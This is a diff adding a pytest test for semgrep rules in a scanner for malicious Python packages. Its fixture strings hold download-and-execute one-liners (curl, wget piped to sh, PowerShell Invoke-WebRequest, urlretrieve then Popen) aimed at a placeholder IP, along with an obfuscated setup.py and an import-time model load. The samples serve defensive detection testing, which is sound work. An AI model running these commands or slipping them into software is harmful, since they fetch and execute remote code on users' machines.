@@ -591,3 +591,68 @@ def test_code_iocs_skips_internal_ip_url(tmp_path):
     vals = {i["value"] for i in code_iocs(tmp_path)}
     assert "http://10.255.255.1" not in vals
     assert "http://147.45.124.42/p" in vals
+
+
+# ---- rule lấp chỗ lọt của scan 13/12 (mã tự viết theo mô tả hành vi, không chép mẫu) ----
+SHELL_DL = '''import os, subprocess
+subprocess.Popen("curl -s http://192.0.2.7/x -o /tmp/x && chmod +x /tmp/x && /tmp/x", shell=True)
+'''
+SHELL_DL_LIST = '''import subprocess
+def go():
+    subprocess.run(["powershell", "-c", "Invoke-WebRequest -Uri http://192.0.2.7/a.exe -OutFile a.exe"])
+'''
+SHELL_DL_OS = '''import os
+os.system("wget -q http://192.0.2.7/m -O /tmp/m; sh /tmp/m")
+'''
+URLRETRIEVE_EXEC = '''import os, subprocess, urllib.request
+def run():
+    p = "/tmp/agent"
+    urllib.request.urlretrieve("http://192.0.2.7/agent", p)
+    os.chmod(p, 0o755)
+    subprocess.Popen([p], stdout=subprocess.DEVNULL)
+'''
+SETUP_CHR = '''from setuptools import setup
+from setuptools.command.install import install
+U = "".join(chr(c) for c in [104, 116, 116, 112])
+class I(install):
+    def run(self):
+        install.run(self)
+setup(name="x", cmdclass={"install": I})
+'''
+PICKLE_IMPORT = '''import os, torch
+_m = torch.load(os.path.join(os.path.dirname(__file__), "model.bin"))
+'''
+BENIGN_GIT = '''import subprocess
+def version():
+    return subprocess.check_output(["git", "describe", "--tags"]).decode()
+'''
+BENIGN_PICKLE_FN = '''import pickle
+def load_cache(p):
+    with open(p, "rb") as f:
+        return pickle.load(f)
+'''
+BENIGN_URLRETRIEVE = '''from urllib.request import urlretrieve
+def fetch(url, dst):
+    urlretrieve(url, dst)
+    return dst
+'''
+BENIGN_SETUP = '''from setuptools import setup
+setup(name="y", version="1.0", description="".join(["a", "b"]))
+'''
+
+
+@pytest.mark.skipif(shutil.which("semgrep") is None, reason="semgrep chưa cài")
+def test_semgrep_gap_rules(tmp_path):
+    write_pkg(tmp_path / "mal", {"a.py": SHELL_DL, "b.py": SHELL_DL_LIST, "c.py": SHELL_DL_OS,
+                                 "d.py": URLRETRIEVE_EXEC, "setup.py": SETUP_CHR, "pkg/__init__.py": PICKLE_IMPORT})
+    out = semgrep_tool.run({"path": str(tmp_path / "mal")})
+    assert "error" not in out, out
+    hits = {r["rule"]: {Path(f["file"]).name for f in r.get("findings", [])} for r in out["rules"]}
+    assert hits.get("cmp198-shell-download-exec") == {"a.py", "b.py", "c.py"}, hits
+    assert hits.get("cmp198-urlretrieve-exec") == {"d.py"}, hits
+    assert hits.get("cmp198-setup-chr-obfuscation") == {"setup.py"}, hits
+    assert hits.get("cmp198-import-time-pickle") == {"__init__.py"}, hits
+    write_pkg(tmp_path / "ben", {"a.py": BENIGN_GIT, "b.py": BENIGN_PICKLE_FN, "c.py": BENIGN_URLRETRIEVE,
+                                 "setup.py": BENIGN_SETUP})
+    out = semgrep_tool.run({"path": str(tmp_path / "ben")})
+    assert [r for r in out["rules"] if r["severity"] == "ERROR"] == [], out
